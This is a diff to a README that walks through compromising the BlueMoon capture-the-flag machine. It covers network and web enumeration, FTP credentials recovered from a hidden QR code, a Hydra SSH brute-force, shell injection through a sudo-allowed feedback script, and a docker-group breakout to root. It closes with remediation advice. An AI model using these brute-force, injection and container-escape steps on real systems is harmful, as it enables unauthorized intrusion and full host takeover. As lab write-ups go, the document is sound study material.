@@ -29,6 +29,151 @@ ifconfig
 nmap -sn 192.168.0.0/24
 ```
 * **Result:** The BlueMoon machine is discovered at `192.168.0.18`.
-e inputs in privileged scripts.
+![image alt](https://github.com/sharah02/Vulnerable-Machine-Bluemoon/blob/e7cddb8782d12ee2537c60ee3cc0f948f29e6a2b/Picture1.png)
+
+### 2. Port & Service Scanning
+Next, we run a full port scan with service version detection (`-sV -p-`) on the target IP to identify open ports and running services.
+
+```bash
+nmap -sV -p- 192.168.0.18
+```
+* **Open Ports Discovered:**
+  * `21/tcp` — **FTP** (`vsftpd 3.0.3`)
+  * `22/tcp` — **SSH** (`OpenSSH 7.9p1 Debian 10`)
+  * `80/tcp` — **HTTP** (`Apache httpd 2.4.38`)
+
+### 3. Web Enumeration
+Navigating to `192.168.0.18` displays a welcome page stating *"Are You Ready To Play With Me .....! THE GAME BEGINS"*. To uncover hidden paths, we run **Gobuster**:
+
+```bash
+gobuster dir -u http://192.168.0.18 -w /usr/share/wordlists/dirbuster/directory-list-2.3-medium.txt
+```
+* **Result:** Found `/hidden_text` (Status: `200`).
+* Navigating to `http://192.168.0.18/hidden_text` shows a maintenance page with a clickable **"Thank You ..."** link.
+* Clicking the link reveals a hidden QR code image (`http://192.168.0.18/.QR_C0d3.png`).
+
+### 4. Decoding the QR Code
+Using an online QR decoder (`zxing.org`), we extract the hidden text inside `.QR_C0d3.png`:
+
+```bash
+#!/bin/bash
+HOST=ip
+USER=userftp
+PASSWORD=ftpp@ssword
+ftp-inv $HOST user $USER $PASSWORD
+bye
+EOF
+```
+* **Extracted FTP Credentials:**
+  * **Username:** `userftp`
+  * **Password:** `ftpp@ssword`
+
+---
+
+## 💻 Phase 2: Gaining Access (Initial Foothold)
+
+### 1. FTP Enumeration
+Using the credentials found in the QR code, we log into the FTP server and download the available files:
+
+```bash
+ftp 192.168.0.18
+# Login with userftp / ftpp@ssword
+ftp> ls
+ftp> get information.txt
+ftp> get p_lists.txt
+ftp> bye
+```
+
+Inspecting the downloaded files on our local Kali machine:
+```bash
+cat information.txt
+```
+> *"Hello robin ...! I'm Already Told You About Your Password Weekness. I will give a Password list. you May Choose Anyone of The Password."*
+
+This reveals a valid system username (`robin`) and a custom password wordlist (`p_lists.txt`).
+
+### 2. SSH Brute-Force Attack
+We use **Hydra** to brute-force the SSH login for the user `robin` using `p_lists.txt`:
+
+```bash
+hydra -l robin -P p_lists.txt ssh://192.168.0.18
+```
+* **Valid Credentials Found:**
+  * **Username:** `robin`
+  * **Password:** `k4rv3ndh4nh4ck3r`
+
+### 3. SSH Login & User-1 Flag
+We connect to the target via SSH and retrieve the first flag from `robin`'s home directory:
+
+```bash
+ssh robin@192.168.0.18
+whoami
+ls -al
+cat user1.txt
+```
+* **Flag 1:** `Fl4g{u5er1r34ch3d5ucc355fully}`
+
+---
+
+## 🚀 Phase 3: Privilege Escalation
+
+### 1. Horizontal Escalation (`robin` $\rightarrow$ `jerry`)
+Checking `sudo` permissions for `robin` reveals that we can execute a script owned by `jerry` without a password:
+
+```bash
+sudo -l
+```
+* **Output:** `(jerry) NOPASSWD: /home/robin/project/feedback.sh`
+
+Inspecting and running the script as `jerry` allows command injection when prompted for feedback. By inputting `/bin/bash`, we spawn a shell as `jerry`:
+
+```bash
+sudo -u jerry /home/robin/project/feedback.sh
+# Enter Your Name : jerry
+# Enter You FeedBack About This Target Machine : /bin/bash
+```
+
+We navigate to `jerry`'s home directory to capture the second flag and upgrade our shell:
+
+```bash
+whoami
+cd /home/jerry
+cat user2.txt
+python -c 'import pty; pty.spawn("/bin/bash")'
+```
+* **Flag 2:** `Fl4g{Y0ur34ch3du53r25uc355ful1y}`
+
+### 2. Vertical Escalation (`jerry` $\rightarrow$ `root`)
+Checking `jerry`'s group memberships reveals that `jerry` belongs to the `docker` group:
+
+```bash
+id
+# uid=1002(jerry) gid=1002(jerry) groups=1002(jerry),114(docker)
+docker image ls
+```
+* **Vulnerability:** Users in the `docker` group can mount the host's root filesystem (`/`) into a container (such as the available `alpine` image) and access the host machine as `root`.
+
+We execute the container breakout command to mount the host root directory to `/mnt` and invoke `chroot`:
+
+```bash
+docker run -v /:/mnt --rm -it alpine chroot /mnt sh
+```
+
+Now running as `root` (`uid=0`), we navigate to `/root` and capture the final flag:
+
+```bash
+id
+cd /root
+ls -al
+cat root.txt
+```
+* **Root Flag:** `Fl4g{r00t-H4ckTh3P14n3t0nc34g41n}`
+
+---
+
+## 🛡️ Security Takeaways & Remediation
+
+1. **Avoid Hardcoded Credentials & Hidden Files:** Storing FTP credentials inside a QR code hidden on a web server leads to unauthorized access. Remove sensitive files from web directories.
+2. **Enforce Strong Password Policies:** The user `robin` used a weak password present in a wordlist. Implement strong password complexity and fail2ban/rate-limiting on SSH.
+3. **Sanitize Script Inputs:** `feedback.sh` executed user input directly without sanitization, allowing arbitrary shell execution (`/bin/bash`). Always validate inputs in privileged scripts.
 4. **Restrict Docker Group Access:** Membership in the `docker` group is equivalent to `root` privileges. Only grant Docker permissions to fully trusted administrators.
-![image alt](https://github.com/sharah02/Vulnerable-Machine-Bluemoon/blob/e7cddb8782d12ee2537c60ee3cc0f948f29e6a2b/Picture1.png) 
